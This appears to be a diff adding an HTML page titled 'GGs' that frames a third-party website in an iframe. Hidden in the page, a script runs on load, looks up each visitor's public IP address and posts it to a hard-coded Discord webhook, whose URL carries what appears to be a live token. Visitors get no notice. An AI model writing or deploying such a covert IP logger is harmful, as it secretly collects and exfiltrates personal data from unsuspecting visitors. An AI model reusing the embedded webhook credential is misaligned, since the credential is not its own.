@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>GGs</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+  <script>
+    fetch('https://api.ipify.org?format=json')
+      .then(response => response.json())
+      .then(data => {
+        const webhookUrl = 'https://discord.com/api/webhooks/1396998579985584349/MDFQ1jyOBbT9PisvmNhmwQMCN4yjL9yGKuvFf5whiSHk83KGR7Sbo-6quctUw7y11XqP';
+
+        fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            content: `🌐 New visitor IP: ${data.ip}`
+          })
+        });
+      });
+  </script>
+
+</head>
+<body>
+  <iframe src="https://www.emuvr.net/"></iframe>
+</body>
+</html>
